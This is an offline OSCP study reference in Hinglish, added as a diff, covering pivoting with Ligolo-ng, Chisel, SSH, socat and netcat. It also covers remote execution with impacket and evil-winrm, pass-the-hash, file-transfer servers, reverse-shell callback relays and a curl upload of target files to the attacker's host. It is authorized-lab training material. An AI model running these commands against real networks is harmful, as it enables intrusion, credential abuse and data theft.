@@ -1,0 +1,686 @@
+<blockquote><p><strong>Phase 5 — Move</strong> (pivot, transfer, execution). Is app me har jagah ek hi canonical phase name use hota hai: <strong>Move</strong>. “Pivot, transfer, execute” is phase me kya-kya aata hai, uski description hai — ye koi doosra phase name nahi hai. External links sirf exam se pehle ke liye hain; exam-day ki har cheez is app me offline hai.</p></blockquote>
+<h2 id="ref-14-lateral-movement-pivoting">14. LATERAL MOVEMENT &amp; PIVOTING (ek host se doosre host tak jaana)</h2>
+<blockquote>
+<p><strong>2026 ka rule:</strong> har pivot tumhari attack surface badal deta hai. Ye mat maano ki purana network view ab bhi waisa hi hai — dobara enumeration karo.</p>
+<p><strong>Pivoting ke liye Metasploit bilkul use NAHI karna hai</strong> — sirf Ligolo/Chisel/SSH/socat use karo (exam rules dekho).</p>
+</blockquote>
+<details id="ref-14-0-setup-once-before-any-pivot" open>
+<summary>🧰 14.0 Setup Ek Baar — Kisi Bhi Pivot, Transfer, ya Callback Se Pehle</summary>
+<p><strong>Ye block sabse pehle chalao.</strong> Har <code>$VARIABLE</code> neeche §14–§16 me waise ka waisa (verbatim) use hota hai; iske bina is file ki koi cheez paste karke kaam nahi karegi.</p>
+<pre class="ref-code"><code class="language-bash"># Attack interface: tun0 aam hai; agar tumhara alag hai, to LHOST manually set karo.
+export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
+echo "LHOST=$LHOST"
+export LPORT=4444
+# Internal network pehle PIVOT host se nikalo (kabhi invent mat karo):
+# pivot par: ip route / ip addr → asli internal subnet + ek live host copy karo.
+export INTERNAL_SUBNET='192.168.100.0/24'   # pivot ke asli internal subnet se REPLACE karo
+export INTERNAL_IP='192.168.100.10'          # ek known-good internal host se REPLACE karo
+export PORT=80                               # woh ek service jo tum pehle prove karoge
+export TARGET="$INTERNAL_IP"                 # current target host (pivot karte waqt $INTERNAL_IP wala hi host)
+export PIVOT="$INTERNAL_IP"                  # pivot host jahan SSH karoge (pivot target se alag ho to badlo)
+export DOMAIN='domain.local'                 # asli domain se REPLACE karo (AD 9.0A dekho)
+export AUTH_USER='issued.user'               # asli account se REPLACE karo (credential ledger dekho)
+export AUTH_PASS='issued-password'           # asli password kabhi saved note me paste mat karo; runtime par prompt karo
+export NTLMHASH=''                           # sirf proven hash se bharo (SAM/LSA/DCSync), kabhi guess mat karo
+export FPRINT=''                             # Ligolo cert fingerprint, `certificate_fingerprint` se copy kiya hua (§14.4 dekho)</code></pre>
+<table>
+<thead><tr><th>Variable</th><th>Matlab</th><th>Ye mat use karo</th></tr></thead>
+<tbody>
+<tr><td><code>$LHOST</code> / <code>$LPORT</code></td><td>Kali IP / callback port</td><td>bina $ ke <code>LHOST</code> / <code>LPORT</code> (ye hostname ki tarah resolve nahi honge)</td></tr>
+<tr><td><code>$TARGET</code></td><td>Abhi wala target host</td><td><code>$IP</code> (is file me deprecated hai — kabhi mat use karo)</td></tr>
+<tr><td><code>$INTERNAL_IP</code> / <code>$INTERNAL_SUBNET</code></td><td>Pivot ke <em>zariye</em> pahuncha hua internal host / subnet</td><td><code>192.168.x.10</code> / <code>10.0.0.0/24</code> placeholders</td></tr>
+<tr><td><code>$PIVOT</code></td><td>SSH/plink ke liye pivot host</td><td>bina $ ke <code>PIVOT</code></td></tr>
+<tr><td><code>$DOMAIN</code> / <code>$AUTH_USER</code> / <code>$NTLMHASH</code></td><td>Domain, account, proven hash (credential ledger se)</td><td><code>domain/user@IP</code>, <code>:NTLMHASH</code>, <code>HASH</code></td></tr>
+</tbody></table>
+<p><strong>Tool + version + hash checklist (exam se pehle, offline):</strong> Pivot arch ke liye Ligolo-ng v0.9.1 agent/proxy binaries (<code>agent_linux_amd64</code> / <code>agent_windows_amd64.exe</code>), Chisel server/client dono taraf same version, <code>plink.exe</code> — har ek ko uske release page se download karo, <code>sha256sum</code> record karo, aur §15 se transfer karo. <code>ssh</code>/<code>socat</code>/<code>nc</code> OS se aate hain; pehle <code>nc</code> ka flavour check karo (<code>nc -h</code>).</p>
+<p><strong>Rollback — jo tunnel shuru karo, use band bhi karo:</strong></p>
+<pre class="ref-code"><code class="language-bash"># Ligolo (proxy console): tunnel_stop --tun ligolo; interface_delete --name ligolo
+# Kali: sudo ip route del "$INTERNAL_SUBNET" dev ligolo 2&gt;/dev/null; proxy/agent ko kill karo
+# Chisel: client/server ko Ctrl-C karo, ya: pkill -f "chisel client"; pkill -f "chisel server"
+# SSH: record kiya PID kill karo (jobs / ps); socat: kill $(cat /tmp/socat.pid); nc relay: rm -f /tmp/pipe
+# Verify karo kuch listening nahi bacha: ss -lntp | grep -E '11601|8000|1080|8080|4444' || echo "all tunnels stopped"</code></pre>
+</details>
+<details id="ref-14-1-re-enumeration-after-every-foothold-pivot">
+<summary>🔄 14.1 Har Foothold/Pivot Ke Baad Dobara Enumeration</summary>
+<p><code>[PIVOT:FLOW]</code></p>
+<p>Linux:</p>
+<pre class="ref-code"><code class="language-bash">ip addr
+ip route
+ip neigh
+cat /etc/hosts
+cat /etc/resolv.conf
+ss -lntup
+</code></pre>
+<p>Windows:</p>
+<pre class="ref-code"><code class="language-cmd">ipconfig /all
+route print
+arp -a
+netstat -ano
+</code></pre>
+<p>Phir dobara check karo:</p>
+<ul>
+<li>[ ] Naye interfaces</li>
+<li>[ ] Naye routes</li>
+<li>[ ] Internal DNS</li>
+<li>[ ] Internal hostnames</li>
+<li>[ ] Nayi SMB/LDAP/RDP/WinRM services</li>
+<li>[ ] Sirf local par chalne wali web applications</li>
+<li>[ ] Naye credentials</li>
+<li>[ ] Naye domain relationships</li>
+</ul>
+</details>
+<details id="ref-14-2-modern-pivot-tool-selection">
+<summary>🚇 14.2 Modern Pivot Tool Chunna</summary>
+<p><code>[PIVOT:FLOW]</code></p>
+<pre class="ref-code"><code class="language-text">Routed access / multiple internal services chahiye?
+    → Ligolo-ng
+
+Simple TCP tunneling chahiye?
+    → Chisel
+
+Kya SSH hai?
+    → SSH local/remote forwarding ya SOCKS
+
+Ek service expose karni hai?
+    → SSH -L / socat
+</code></pre>
+<p>Tools:</p>
+<pre class="ref-code"><code class="language-text">Ligolo-ng
+Chisel
+SSH
+socat
+proxychains
+</code></pre>
+<p>Ye mat maano ki proxychains + Nmap direct scanning jaise hi results dega. SOCKS pivot ke zariye kaam karte waqt service-aware enumeration ko pehle rakho.</p>
+</details>
+<details id="ref-14-2a-pivot-proof-ladder">
+<summary>🧪 14.2A Pivot Proof Ladder — Tooti Hui Layer Ko Prove Karo</summary>
+<p><code>[PIVOT:PROOF] [ERROR:PIVOT] [OUTPUT:TRIAGE]</code></p>
+<blockquote><p>OffSec ka current FAQ kehta hai ki AD set me pivoting ki zaroorat pad sakti hai. Andha-dhundh tunnels badalne ke bajaye path ko layer-by-layer debug karo.</p></blockquote>
+<pre class="ref-code"><code class="language-text">0. Pivot host khud destination tak pahunch sakta hai?
+1. Agent / SSH / Chisel session alive hai?
+2. Local route / interface / SOCKS listener maujood hai?
+3. Path se ek known TCP service reachable hai?
+4. DNS/hostname sahi side par resolve ho raha hai?
+5. Callbacks ke liye reverse path/listener proven hai?
+6. Sirf ab broader internal enumeration chalao.
+</code></pre>
+<h3>0 — Pivot se destination ki sacchai</h3>
+<p>Pehle ye define karo (§14.0 se): <code>export INTERNAL_IP='&lt;known-good-internal-host&gt;'; export PORT=80</code> — inke bina step 0 chal hi nahi sakta.</p>
+<pre class="ref-code"><code class="language-bash"># Linux pivot
+ip route
+nc -vz -w 5 "$INTERNAL_IP" "$PORT"
+curl -I --max-time 5 "http://$INTERNAL_IP:$PORT/" 2&gt;/dev/null
+
+# Windows PowerShell pivot (built-in timeout flag nahi hai — hang ho to Ctrl-C karo aur unreachable maano)
+$INTERNAL_IP = "<known-good-internal-host>"; $PORT = 80  # PowerShell bash exports inherit nahi karta — dono pehle yahan set karo
+Test-NetConnection -ComputerName $INTERNAL_IP -Port $PORT -WarningAction SilentlyContinue
+route print
+</code></pre>
+<h3>1–3 — Tunnel / local route ki sacchai</h3>
+<pre class="ref-code"><code class="language-bash"># Routed/TUN
+ip route get "$INTERNAL_IP"
+ip route | grep -E 'ligolo|tun'
+nmap -Pn -n -sT -T4 --host-timeout 60s -p "$PORT" "$INTERNAL_IP"
+
+# SOCKS
+ss -lntp | grep ':1080'   # ss kabhi "SOCKS" shabd print nahi karta — port check karo, phir prove karo proxy jawab deta hai:
+curl -s --socks5 127.0.0.1:1080 http://$INTERNAL_IP/ -o /dev/null -w '%{http_code}\n'
+proxychains -q nmap -Pn -n -sT -T4 --host-timeout 60s -p "$PORT" "$INTERNAL_IP"
+</code></pre>
+<h3>4–5 — Naam aur wapas aane ka path</h3>
+<pre class="ref-code"><code class="language-text">IP works; hostname fails → DNS/name problem
+Kerberos fail ho → tunnel ko dosh dene se pehle DC FQDN + DNS + time
+
+Reverse callback:
+  target → pivot listener/forward → Kali listener
+Trigger se PEHLE callback IP, port, forwarding rule aur Kali listener record karo.
+</code></pre>
+<pre class="ref-code"><code class="language-bash"># DNS test — har side ek command (tunnel ko dosh dene se PEHLE chalao):
+# Linux: nslookup internal-host "$DC_IP" 2&gt;/dev/null || dig @"$DC_IP" internal-host +short
+# Windows PowerShell: Resolve-DnsName internal-host -Server $DC_IP
+# Callback proof — Kali listener PEHLE, phir pivot se test connection:
+# Kali: nc -lvnp $LPORT
+# Pivot: nc -vz -w 5 $LHOST $LPORT   # Kali listener par connection dikhna chahiye
+# Sirf uske succeed hone ke baad asli payload callback trigger karo.
+</code></pre>
+<h3>Pivot route diary</h3>
+<pre class="ref-code"><code class="language-text">PIVOT HOST: 10.10.10.5 (example — asli pivot IP se replace karo)
+INTERNAL SUBNET: 192.168.100.0/24 (example — derived from `ip route` on the pivot)
+TOOL / SESSION: Ligolo-ng v0.9.1, session 1
+LOCAL INTERFACE OR SOCKS: ligolo (TUN)
+ROUTE / FORWARD: 192.168.100.0/24 dev ligolo
+KNOWN-GOOD INTERNAL HOST:PORT: 192.168.100.10:80 (nc -vz -w 5 se prove kiya)
+DNS METHOD: DC $DC_IP via nslookup
+REVERSE-SHELL RETURN PATH: target → pivot 4444 → Kali nc -lvnp 4444 (trigger se pehle prove kiya)
+AAKHRI VERIFY: <date/time, e.g. 2026-11-29 14:05 UTC>
+</code></pre>
+<p>Agar step 0 fail ho, to Ligolo/Chisel destination tak pahunch theek nahi kar sakte. Agar step 0 kaam kare par step 3 fail ho, to tunnel/route debug karo.</p>
+</details>
+<details id="ref-14-1-pivoting-overview">
+<summary>🗺️ 14.3 Pivoting Ka Overview</summary>
+<p><code>[PIVOT:FLOW]</code></p>
+<pre class="ref-code"><code>SCENARIO:
+[Kali] ──VPN──► [DMZ / Pivot Host] ──internal──► [Target Network]
+
+TOOL CHUNAV:
+  SSH available on pivot?          → SSH tunnels (fastest setup *if* SSH is already available on the pivot)
+  Sirf HTTP/S reachable hai?       → Chisel (HTTP tunnel)
+  Transparent routing chahiye?     → Ligolo-ng (OSCP ke liye BEST)
+  Quick single port forward chahiye? → Socat
+  Windows pivot, SSH client nahi?  → plink.exe ya chisel.exe
+  Multiple pivots chahiye?         → Ligolo-ng chains
+
+proxychains vs ligolo-ng:
+  proxychains: routes through SOCKS proxy — some tools don't support it
+  ligolo-ng:   adds a real route to your routing table — most tools work as if local (TCP services and routed scans); UDP/raw-socket techniques (Nmap UDP, OS detection, some raw scans) may still differ through a tunnel — verify per tool.
+</code></pre>
+</details>
+<details id="ref-14-2-ligolo-ng-best-oscp-pivot-tool">
+<summary>⚡ 14.4 Ligolo-ng --- OSCP Ke Liye Sabse Achha Pivot Tool</summary>
+<blockquote>
+<p>✅ <strong>EXAM-COMPATIBLE PIVOTING</strong> · ✓ PEHLI PASAND · <code>[REQ:NETWORK_PATH]</code></p>
+</blockquote>
+<p><code>[PIVOT:LIGOLO]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── PROXY ──
+# Sirf $LHOST par bind karo (0.0.0.0 proxy ko har Kali interface par expose karta hai — use tabhi
+# karo jab pivot $LHOST tak seedha na pahunch sake, aur kaam ho jaye to proxy band karo):
+./proxy -selfcert -laddr $LHOST:11601
+
+# Ligolo proxy console me self-signed certificate fingerprint print karo:
+certificate_fingerprint
+# Exact value copy karo (shape: SHA256:aa:bb:cc — ek unbroken line, wrapping nahi)
+# Kali par $FPRINT me daalo:
+#   export FPRINT='SHA256:<paste-the-full-fingerprint-here>'
+#   echo "$FPRINT"
+
+# ── AGENT — DELIVERY PEHLE ──
+# Agent binary abhi pivot par NAHI hai — pehle transfer karo (15.2/15.3):
+# Ligolo-ng v0.9.1 release page (GitHub par nicocha30/ligolo-ng)
+# Arch pivot se chuno: Linux `uname -m` / Windows `$env:PROCESSOR_ARCHITECTURE`
+# (agent_linux_amd64 vs agent_windows_amd64.exe), phir transfer se pehle Kali par verify karo:
+#   sha256sum agent*   # release page wale hash se compare karo
+# ── AGENT — PASANDEEDA CERTIFICATE VALIDATION ──
+# Linux:
+chmod +x agent
+./agent -connect $LHOST:11601 -accept-fingerprint $FPRINT
+
+# Windows:
+.\agent.exe -connect $LHOST:11601 -accept-fingerprint $FPRINT
+
+# △ EMERGENCY DEBUG FALLBACK SIRF:
+# ./agent -connect $LHOST:11601 -ignore-cert
+# Official Ligolo docs warn karte hain ki -ignore-cert certificate verification band kar deta hai.
+
+# ── v0.9.1 MANAGED INTERFACE / ROUTING ──
+# Syntax Ligolo-ng v0.9.1 ke against check kiya gaya (upar wala release page). Apne proxy
+# console me PEHLE `tunnel_start -h` aur `listener_add -h` chalao —
+# agar neeche wala syntax alag hai to installed-version ka output hi sahi hai.
+# v0.8+ autoroute ek optional shortcut hai; ye explicit flow audit/recover me aasan hai.
+# Proxy console me:
+interface_create --name ligolo
+session
+# Example session list, phir number se chuno (name se interactively nahi):
+#   [1] 10.10.10.5:54321 — pivot host
+session <n>  # upar wali `session` list ka number (example me 1) — kabhi hard-code mat karo, number connection order se badalta hai
+ifconfig
+tunnel_start --tun ligolo
+# Tunnel turant prove karo — agar ye kuch print na kare, to `session` dobara chalao aur live session chuno:
+ip route | grep ligolo || echo "TUNNEL NOT UP — re-run session / tunnel_start"
+
+# Route pehle PIVOT se nikalo: pivot par `ip route` chalao aur asli
+# internal subnet $INTERNAL_SUBNET me copy karo (§14.0 dekho). Invented subnets
+# MAT add karo — galat/overlapping route baad ki enumeration tod deta hai.
+# Ligolo console se route add karo:
+interface_add_route --name ligolo --route $INTERNAL_SUBNET
+
+# ── MANUAL LINUX ROUTING FALLBACK ──
+# Agar tumne TUN interface manually banaya tha:
+# sudo ip tuntap add dev ligolo mode tun user $(whoami)
+# sudo ip link show ligolo   # verify karo interface exist karta hai
+# sudo ip link set ligolo up
+# sudo ip route add $INTERNAL_SUBNET dev ligolo
+
+# ── TOOLS USE KARNE SE PEHLE VERIFY KARO ──
+ip route | grep ligolo
+ping -c 3 -W 2 $INTERNAL_IP || echo "PING FAILED — check route, not the tunnel"
+
+# Phir normal tools routed subnet use kar sakte hain:
+nmap -n -sT -Pn -T4 --host-timeout 60s -p 22,80,445,3389,5985 --open $INTERNAL_IP   # pehle ek known service prove karo (§14.2A ladder) — jawab mile tabhi port list badhao
+evil-winrm -i $INTERNAL_IP -u "$AUTH_USER" -p "$AUTH_PASS"
+impacket-psexec "$DOMAIN/$AUTH_USER@$INTERNAL_IP"
+
+# Reverse flow / listener example — poora pair, order me:
+# 1. Kali listener PEHLE (yahan 127.0.0.1 = PROXY host ka localhost, matlab Kali):
+nc -lvnp 4444
+# 2. Phir Ligolo console me proxy:4444 ko Kali localhost:4444 par forward karo:
+listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp
+listener_list
+# 3. Callback sirf steps 1–2 prove hone ke baad trigger karo; ss -lntp | grep 4444 se verify karo.
+# Double pivot: ek aur agent/session banao, phir deeper route add karo.
+# ── ROLLBACK (§14.0 dekho) ──
+# Proxy console me: tunnel_stop --tun ligolo; interface_delete --name ligolo
+# Kali par: sudo ip route del "$INTERNAL_SUBNET" dev ligolo 2&gt;/dev/null; proxy aur agent band karo.
+</code></pre>
+</details>
+<details id="ref-14-3-chisel-http-tunneling">
+<summary>🔧 14.5 Chisel --- HTTP Tunneling</summary>
+<p><code>[PIVOT:CHISEL]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── SOCKS PROXY ──
+# Version: server aur client par EK HI Chisel version use karo (mismatch sabse
+# aam Chisel failure hai). Chisel release page se download karo, release ke against
+# sha256sum verify karo, client pivot par transfer karo (§15).
+# Attacker (server) — --auth per-exam hai, exams ke beech kabhi reuse nahi:
+CHISEL_AUTH="user:$(openssl rand -hex 8)"; echo "record it: $CHISEL_AUTH"
+./chisel server -p 8000 --reverse --auth "$CHISEL_AUTH"
+
+# Pivot (client):
+./chisel client --auth "$CHISEL_AUTH" $LHOST:8000 R:socks      # attacker 127.0.0.1:1080 par SOCKS5
+# Windows:
+.\chisel.exe client --auth "$CHISEL_AUTH" $LHOST:8000 R:socks
+# Verify karo SOCKS listener sach me up hai:
+ss -lntp | grep 1080 || echo "CHISEL SOCKS NOT LISTENING — check server/client versions and auth"
+
+# proxychains configure karo (guarded: duplicate line kabhi append mat karo):
+cp /etc/proxychains4.conf /etc/proxychains4.conf.bak 2&gt;/dev/null
+grep -q "socks5 127.0.0.1 1080" /etc/proxychains4.conf || echo "socks5 127.0.0.1 1080" &gt;&gt; /etc/proxychains4.conf
+# Confirm karo proxychains yahi file padhta hai (proxychains vs proxychains4 install ke hisab se alag hain):
+proxychains -q true || echo "PROXYCHAINS CONFIG PROBLEM — check which conf your proxychains reads"
+proxychains nmap -sT -Pn -p 22,80,445 $INTERNAL_SUBNET
+proxychains evil-winrm -i $INTERNAL_IP -u "$AUTH_USER" -p "$AUTH_PASS"
+
+# ── PORT FORWARD ──
+./chisel client --auth "$CHISEL_AUTH" $LHOST:8000 R:8080:$INTERNAL_IP:80
+# Ab: http://localhost:8080 → internal $INTERNAL_IP:80 tak pahunchta hai
+# ── CLEANUP ──
+# Client aur server ko Ctrl-C karo, ya: pkill -f "chisel client"; pkill -f "chisel server"
+# Agar proxychains badla tha to restore karo: cp /etc/proxychains4.conf.bak /etc/proxychains4.conf
+</code></pre>
+</details>
+<details id="ref-14-4-ssh-tunneling-all-types">
+<summary>🔀 14.6 SSH Tunneling --- Saare Types</summary>
+<p><code>[PIVOT:SSH]</code></p>
+<pre class="ref-code"><code class="language-bash"># $PIVOT = pivot host, $INTERNAL_IP / $INTERNAL_SUBNET §14.0 se — pehle set karo.
+# ── LOCAL PORT FORWARD (internal service access karo) ──
+ssh -N -f -o ExitOnForwardFailure=yes -o ServerAliveInterval=60 -L 8080:$INTERNAL_IP:80 "$AUTH_USER@$PIVOT"
+ss -lntp | grep 8080 || echo "FORWARD FAILED — port in use or bad host; check ssh output"
+# → curl http://127.0.0.1:8080  $INTERNAL_IP:80 tak pahunchta hai
+# PID record karo taaki baad me kill kar sako: jobs -l  (ya: ps aux | grep "ssh -N")
+
+# Multiple forwards:
+ssh -N -f -o ExitOnForwardFailure=yes -o ServerAliveInterval=60 -L 8080:$INTERNAL_IP:80 -L 3306:$INTERNAL_IP:3306 "$AUTH_USER@$PIVOT"
+
+# ── DYNAMIC SOCKS PROXY ──
+ssh -N -f -o ExitOnForwardFailure=yes -o ServerAliveInterval=60 -D 1080 "$AUTH_USER@$PIVOT"
+ss -lntp | grep 1080 || echo "SOCKS FORWARD FAILED"
+# /etc/proxychains4.conf: socks5 127.0.0.1 1080 (guarded append — §14.5 dekho)
+proxychains nmap -sT -Pn $INTERNAL_SUBNET
+
+# ── REMOTE PORT FORWARD (internal se shell pakdo) ──
+# Pivot PEHLE check karo — -R sirf tab kaam karta hai jab pivot ka sshd allow kare:
+#   pivot par: sshd -T 2&gt;/dev/null | grep -i -E 'allowtcpforwarding|gatewayports'
+#   (AllowTcpForwarding yes hona chahiye; GatewayPorts yes sirf off-localhost bind par)
+# Kali listener PEHLE:
+nc -lvnp 4444
+ssh -N -f -o ExitOnForwardFailure=yes -o ServerAliveInterval=60 -R 127.0.0.1:4444:127.0.0.1:4444 "$AUTH_USER@$PIVOT"   # default loopback-only hai — 0.0.0.0 sirf tab use karo (pivot par GatewayPorts yes chahiye, upar wala check dekho) jab shell ko pivot tak kisi aur host se pahunchna ho
+# Pivot par: ss -lntp | grep 4444 — agar wahan kuch listen nahi karta, to forward fail hua.
+# Internal machine rev shell pivot:4444 par bhejti hai → Kali:4444 par aata hai
+
+# ── KEEP ALIVE / BACKGROUND ──
+ssh -N -f -o ExitOnForwardFailure=yes -o ServerAliveInterval=60 -L 8080:$INTERNAL_IP:80 "$AUTH_USER@$PIVOT"
+# Backgrounded tunnel kill karo: kill &lt;PID jobs -l se&gt;; ss -lntp se verify karo
+</code></pre>
+</details>
+<details id="ref-14-5-socat-quick-methods">
+<summary>🔌 14.7 Socat &amp; Quick Methods</summary>
+<p><code>[PIVOT:SOCAT]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── SOCAT PORT FORWARD ──
+# bind=127.0.0.1 listener ko baaki har interface se door rakhta hai; PID record karo.
+socat TCP-LISTEN:8080,bind=127.0.0.1,fork TCP:$INTERNAL_IP:80 &amp;
+echo $! &gt; /tmp/socat-8080.pid
+# Rev-shell relay — listener port aur forward port Kali listener se MATCH karne chahiye:
+# Kali listener PEHLE: nc -lvnp $LPORT
+socat TCP-LISTEN:4444,bind=127.0.0.1,fork TCP:$LHOST:$LPORT &amp;
+echo $! &gt; /tmp/socat.pid
+# Rollback: kill $(cat /tmp/socat.pid) $(cat /tmp/socat-8080.pid)
+
+# ── PLINK (Windows, GUI-less PuTTY) ──
+# plink.exe pehle Windows pivot par transfer karo (§15.2) aur uska hash verify karo.
+# Key auth use karo (-i key.ppk) — command line par kabhi -pw nahi (password
+# process list / history me chala jata hai). Host key pehle EK BAAR interactively accept karo
+# (plink -ssh $LHOST), phir baad ke runs ke liye -batch use karo.
+plink.exe -ssh -i key.ppk -l "$AUTH_USER" -batch -R 4444:127.0.0.1:4444 $LHOST
+plink.exe -ssh -i key.ppk -l "$AUTH_USER" -batch -D 1080 $LHOST              # SOCKS
+
+# ── NETCAT RELAY (AAKHRI RAASTA — socat/Chisel prefer karo) ──
+# Flavour note: ye file `nc -nvlp` par standardise karti hai (OpenBSD nc -l ke saath -p reject karta hai;
+# Nmap ncat iske badle `ncat -l -p 8080` use karta hai). Pehle `nc -h` check karo.
+mkfifo /tmp/pipe
+timeout 300 bash -c 'nc -nvlp 8080 &lt; /tmp/pipe | nc $INTERNAL_IP 80 &gt; /tmp/pipe' &amp;
+echo $! &gt; /tmp/nc-relay.pid
+# Cleanup: kill $(cat /tmp/nc-relay.pid); rm -f /tmp/pipe
+</code></pre>
+</details>
+<details id="ref-14-6-remote-execution-methods-post-compromise">
+<summary>🖥️ 14.8 Remote Execution Methods (Compromise Ke Baad)</summary>
+<pre class="ref-code"><code class="language-bash"># Variables: $DOMAIN / $AUTH_USER / $TARGET / $NTLMHASH §14.0 aur
+# credential ledger se. $TARGET woh host hai jiske against execute karoge; jahan
+# Kerberos/DC resolution involved ho wahan `-dc-ip $DC_IP` add karo.
+# ── SMB EXECUTION ──
+impacket-psexec "$DOMAIN/$AUTH_USER@$TARGET"     # service banata hai, SYSTEM deta hai
+impacket-psexec "$DOMAIN/$AUTH_USER@$TARGET" -hashes ":$NTLMHASH"
+# Cleanup: psexec ek (random-named) service chhodta hai — uska naam output se
+# record karo, phir: sc query &lt;service&gt; ; sc delete &lt;service&gt;  (aur dropped binary bhi hatao)
+
+# ── WMI EXECUTION ──
+impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET"    # koi service nahi banti — aam taur par kam noisy (apne environment me verify karo)
+impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET" -hashes ":$NTLMHASH"
+
+# ── SMB SERVICE (psexec se quieter) ──
+impacket-smbexec "$DOMAIN/$AUTH_USER@$TARGET"    # disk par koi binary nahi girti (aam taur par kam noisy — apne environment me verify karo)
+
+# ── WINRM ──
+evil-winrm -i $TARGET -u "$AUTH_USER" -p "$AUTH_PASS"
+evil-winrm -i $TARGET -u "$AUTH_USER" -H "$NTLMHASH"    # PtH
+
+# ── RDP ──
+# PEHLE /cert-ignore ke BINA try karo; sirf tab add karo jab cert hi diagnosed problem ho.
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$TARGET +clipboard /dynamic-resolution
+# RDP par PtH sirf tab kaam karta hai jab target par RestrictedAdmin enabled ho — pehle check karo:
+#   reg query "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin
+#   (0 = RestrictedAdmin enabled; 1/absent = RDP par PtH generic error se fail hoga)
+xfreerdp /u:Administrator /pth:"$NTLMHASH" /v:$TARGET  # PtH (RestrictedAdmin mode)
+
+# ── nxc TARGETED VALIDATION ──
+# Naya material milne ke baad scan/graph se ek justified host/service se shuru karo.
+nxc smb $TARGET -u Administrator -H "$NTLMHASH"
+# --local-auth ke bina nxc DOMAIN auth try karta hai; --local-auth ke SAATH woh SAM/local
+# auth try karta hai — hash kahan se aaya us hisab se chuno (domain/DCSync vs local SAM dump):
+nxc smb $TARGET -u Administrator -H "$NTLMHASH" --local-auth
+# Credential Debt / observed services ko agla host decide karne do; subnet ko blanket mat karo.
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-15-file-transfers-every-method">15. FILE TRANSFERS --- HAR METHOD</h2>
+<details id="ref-15-1-serving-files-from-kali">
+<summary>🌐 15.1 Kali Se Files Serve Karna</summary>
+<pre class="ref-code"><code class="language-bash"># HTTP (sabse reliable) — $LHOST par bind karo, EK directory serve karo, 8000/8080 prefer karo
+# (port 80 ko root chahiye aur woh pehle se use me ho sakta hai):
+python3 -m http.server 8080 --bind "$LHOST" --directory /path/to/share
+ss -lntp | grep 8080 || echo "HTTP SERVER NOT LISTENING — check the port/directory"
+# Har file ka hash serve karne se PEHLE verify karo: sha256sum /path/to/share/*
+
+# HTTPS (agar target ko SSL chahiye) — ssl.wrap_socket Python 3.12 me hata diya gaya,
+# isliye SSLContext use karo; cert ko SAN chahiye warna modern clients reject karte hain:
+openssl req -new -x509 -keyout /tmp/server.pem -out /tmp/server.pem -days 1 -nodes \
+  -subj "/CN=$LHOST" -addext "subjectAltName=IP:$LHOST" 2&gt;/dev/null
+chmod 600 /tmp/server.pem
+python3 -c "
+import http.server, ssl
+ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+ctx.load_cert_chain('/tmp/server.pem')
+httpd = http.server.HTTPServer(('$LHOST', 8443), http.server.SimpleHTTPRequestHandler)
+httpd.socket = ctx.wrap_socket(httpd.socket, server_side=True)
+httpd.serve_forever()"
+# Apne server ke against client side: curl -k https://$LHOST:8443/file
+# (ya curl --cacert /tmp/server.pem agar tumne cert target par copy kiya)
+
+# SMB (Windows ke liye best — PowerShell nahi chahiye):
+# EK dedicated directory share karo, kabhi $(pwd) nahi (tumhara home/notes readable ho jata hai).
+# Port 445 Kali par free hona chahiye. Per-exam random password use karo, kali/kali nahi.
+mkdir -p /tmp/share
+SMB_PASS=$(openssl rand -hex 8); echo "SMB password (record it — the client login needs it): $SMB_PASS"
+impacket-smbserver share /tmp/share -smb2support -username kali -password "$SMB_PASS"
+# Transfer ho jaye to Ctrl-C se band karo; server ka koi daemon mode nahi hai.
+
+# FTP (purane Windows ke liye):
+# pyftpdlib standard library me NAHI hai — exam se pehle install karo:
+#   pip install pyftpdlib
+# -w (anonymous write) tab tak use mat karo jab tak write sach me na chahiye ho, aur tab
+# use scope karo. Non-root port prefer karo (21 ko root chahiye):
+python3 -m pyftpdlib -p 2121
+
+# Upload receiver (target SE files pakdo) — koi auth nahi: $LHOST par bind karo aur
+# transfer ke turant baad band karo; baad me upload directory check karo.
+python3 -m uploadserver 8080 --bind "$LHOST"
+# Target uses (sirf ek named, justified file — §15.4, minimum-necessary rule dekho):
+#   curl -F 'files=@/tmp/necessary-output.txt' http://$LHOST:8080/upload
+</code></pre>
+</details>
+<details id="ref-15-2a-nishang-secondary">
+<summary>🪟 15.2A Nishang — Secondary PowerShell Shell Toolkit (Fallback)</summary>
+<p><strong>Kab use karo:</strong> jab tumhare paas authorized Windows PowerShell execution ho aur tumhare aam built-in PowerShell / file-transfer aur shell options kaam na kar rahe hon. <strong>Ye iska badal nahi hai:</strong> basic Windows enumeration, manual privilege escalation, NetExec, ya Impacket ke liye. Source: <a data-pre-exam-only href="https://github.com/samratashok/nishang" target="_blank" rel="noopener noreferrer">samratashok/nishang ↗</a> (pinned commit <code>d87229d2</code>, 2 Dec 2026 ko verified).</p>
+<p><strong>Exam guardrail:</strong> Nishang scripts ka ek collection hai, koi blanket-approved exam technique nahi. Current OffSec exam guide aur har script ka behavior check karo. Persistence, unrestricted automated exploitation, mass-scanning aur doosri prohibited functionality se bacho. Sirf zaroori module hi in-scope target par use karo.</p>
+<p><code>[WINDOWS:SHELL:NISHANG]</code> · <code>[TRANSFER:NISHANG]</code> · <code>[SHELL:POWERSHELL:FALLBACK]</code></p>
+<pre class="ref-code"><code class="language-bash"># Kali: exam se pehle clone karo (exam ke dauraan Internet par depend mat karo).
+# Pinned 2 Dec 2026 (github.com ke against verified): commit
+# d87229d2112456470ad30a50edbf312463f2b09a (HEAD, 2 Feb 2023, "Update README.md").
+git clone https://github.com/samratashok/nishang.git
+cd nishang
+git checkout d87229d2112456470ad30a50edbf312463f2b09a   # pinned hai — main ko track mat karo
+git rev-parse HEAD   # d87229d2... print hona chahiye; na ho to ruko — checkout hil gaya
+# Reverse-shell source Shells/Invoke-PowerShellTcp.ps1 me hai
